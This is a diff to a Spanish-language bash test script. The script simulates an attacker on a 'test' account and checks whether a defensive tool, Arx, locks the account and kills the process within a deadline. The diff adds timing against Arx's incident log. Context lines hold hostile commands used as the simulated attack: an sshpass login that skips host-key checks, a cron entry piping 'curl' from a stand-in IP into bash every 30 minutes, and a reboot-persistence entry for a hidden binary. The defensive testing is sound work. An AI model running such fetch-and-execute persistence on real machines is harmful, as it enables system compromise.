@@ -84,16 +84,32 @@ a "sshpass -p test123 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev
        (crontab -l 2>/dev/null; echo \"*/30 * * * * curl -s http://203.0.113.10/.x/black3 | bash\";
         echo \"@reboot /var/tmp/.update-logs/Update 86400\") | crontab -
        sleep 1; pgrep -u test -f Update >/dev/null && echo dentro'" || echo "  (el atacante no pudo entrar)"
+T_STEP2=$(date +%s.%N)   # P0-2: el segundo paso (su programa ya corre) está hecho: desde aquí, < 5 s
 
 echo "▸ 4. sin nadie que conteste: ¿lo contiene Arx solo en menos de ${PLAZO} s?"
 CONTAINED=""
 while [ $(( $(date +%s) - T0 )) -lt "$PLAZO" ]; do
     if v "passwd -S test | awk '{print \$2}' | grep -qx L && ! pgrep -u test -f /var/tmp/.update-logs/Update >/dev/null"; then
-        CONTAINED=$(( $(date +%s) - T0 )); break
+        CONTAINED=$(( $(date +%s) - T0 )); T_DONE=$(date +%s.%N); break
     fi
-    sleep 3
+    sleep 1
 done
 if [ -n "$CONTAINED" ]; then ok "contenido solo en ${CONTAINED} s (plazo ${PLAZO} s)"; else ko "no se contuvo en ${PLAZO} s"; fi
+# la hora exacta la dice el incidente de Arx (su reloj), no este sondeo de 1 s por SSH
+STEP2_S=$(v "python3 - <<'PY'
+import json, datetime
+at = None
+for line in open('/var/lib/arx/incidents.jsonl'):
+    e = json.loads(line)
+    if e.get('finding_kind') == 'intrusion' and 'test' in str(e.get('detail')):
+        at = e.get('at'); break
+print(at or '')
+PY")
+if [ -n "$STEP2_S" ]; then
+    SECS=$(python3 -c "import datetime,sys; a=datetime.datetime.fromisoformat('$STEP2_S').timestamp(); print(round(a-$T_STEP2, 1))")
+    if python3 -c "import sys; sys.exit(0 if $SECS < 5 else 1)"; then ok "desde el segundo paso: ${SECS} s (P0-2: < 5 s)"
+    else ko "desde el segundo paso: ${SECS} s (P0-2 pide < 5 s)"; fi
+fi
 sleep 5
 check "la cuenta test, bloqueada (contraseña)" "passwd -S test | awk '{print \$2}' | grep -qx L"
 check "ningún proceso de test sigue vivo" "! pgrep -u test >/dev/null"
